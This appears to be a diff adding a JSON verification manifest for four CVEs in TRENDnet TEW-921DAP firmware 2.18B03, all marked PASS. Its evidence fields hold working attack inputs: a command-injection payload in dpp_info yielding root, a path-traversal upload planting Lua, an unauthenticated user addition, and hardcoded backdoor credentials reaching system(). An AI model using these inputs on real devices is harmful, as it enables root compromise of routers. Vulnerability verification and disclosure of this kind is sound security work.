@@ -1,0 +1,66 @@
+{
+  "schema": 1,
+  "software": "TRENDnet TEW-921DAP",
+  "version": "2.18B03",
+  "image": {
+    "tag": "tew-921dap:2.18b03",
+    "digest": "sha256:ad922c175d1328922b23f65dbf2e1aa7ee1b8e6d88fc9709cd29932b0d7e9c0f"
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-155980",
+      "title": "TRENDnet TEW-921DAP 2.18B03 /www/json/ezmesh_connect.lua handle_request dpp_info OS command injection (root RCE)",
+      "verdict": "PASS",
+      "evidence": "verdict 7508 gate without token; with default auto-login token POST /json/ezmesh_connect dpp_info=$(id>/www/RV-9e98f005a039ee79ab52daab.html) -> GET /RV-9e98f005a039ee79ab52daab.html = uid=0(root) gid=0(root) groups=0(root)",
+      "poc": "poc/CVE-2026-155980.py",
+      "report": "REPORT-CVE-2026-155980.md",
+      "verified_at": "2026-12-20T16:15:07Z",
+      "nonce": "RV-9e98f005a039ee79ab52daab",
+      "pcap": "evidence/CVE-2026-155980.pcap",
+      "pcap_sha256": "9f4b1160fc5884ee6d98eea147ba3f77841fca2986636232a49cc234cda6ab87",
+      "pcap_packets": 122
+    },
+    {
+      "id": "CVE-2026-155983",
+      "verdict": "PASS",
+      "evidence": "7508 without token; with default auto-login token POST /json/data captive_portal.config.cloud_user_list_add user=rvuRV44b7fde5f7c79046d0 -> user_list={\"captive_portal.config.user_list\": [\"rvuRV44b7fde5f7c79046d0;rvpRV44b7fde5f7c79046d0;yes;60\"]}",
+      "verified_at": "2026-12-20T16:37:32Z",
+      "nonce": "RV-44b7fde5f7c79046d0aee94a",
+      "poc": "poc/CVE-2026-155983.py",
+      "pcap": "evidence/CVE-2026-155983.pcap",
+      "pcap_sha256": "f51e1a79485588b6731fda807ecda4d1c930690ea65fb093c1cefaf4966b1d76",
+      "pcap_packets": 87,
+      "title": "TRENDnet TEW-921DAP 2.18B03 /www/json/get_func.lua cloud_user_list_add (JSON dispatcher) missing authentication",
+      "discovered_from": "CVE-2026-155980",
+      "report": "REPORT-CVE-2026-155983.md"
+    },
+    {
+      "id": "CVE-2026-155982",
+      "verdict": "PASS",
+      "evidence": "7508 without token; with default auto-login token upload file_path=/../json/ file=rvmodRV0355bf37f8d891ac16efdb.lua -> GET /json/rvmodRV0355bf37f8d891ac16efdb = lua-ok RV-0355bf37f8d891ac16efdbee",
+      "verified_at": "2026-12-20T16:37:32Z",
+      "nonce": "RV-0355bf37f8d891ac16efdbee",
+      "poc": "poc/CVE-2026-155982.py",
+      "pcap": "evidence/CVE-2026-155982.pcap",
+      "pcap_sha256": "2e432f23d2a60a5b85489f9595fbf958afbc897d95fc511b76e8a8e2286827c8",
+      "pcap_packets": 102,
+      "title": "TRENDnet TEW-921DAP 2.18B03 /www/cgi/ssi ICP upload file_path path traversal -> arbitrary file write (Lua /json execution)",
+      "discovered_from": "CVE-2026-155980",
+      "report": "REPORT-CVE-2026-155982.md"
+    },
+    {
+      "id": "CVE-2026-155984",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /secmark1524.cgi accu=mp1524 pass=kmark43 code=smpwdc hash=/lJ9NwfO3rRGcAkzv49mmA1 cmds=\"tftpd 1>/dev/console\" -> system() ran (tftpd usage count 0 -> 1); control with wrong accu did not change the console",
+      "verified_at": "2026-12-20T16:37:32Z",
+      "nonce": "RV-634014ba06065a4229650338",
+      "poc": "poc/CVE-2026-155984.py",
+      "pcap": "evidence/CVE-2026-155984.pcap",
+      "pcap_sha256": "0fd3fbd0fe1e0d6ce275a972d3b048c90b2cff098fb31a11dd89c074b5906423",
+      "pcap_packets": 46,
+      "title": "TRENDnet TEW-921DAP 2.18B03 /www/cgi/ssi missing authentication (/secmark1524.cgi hardcoded mp_setkey -> root system())",
+      "discovered_from": "CVE-2026-155980",
+      "report": "REPORT-CVE-2026-155984.md"
+    }
+  ]
+}
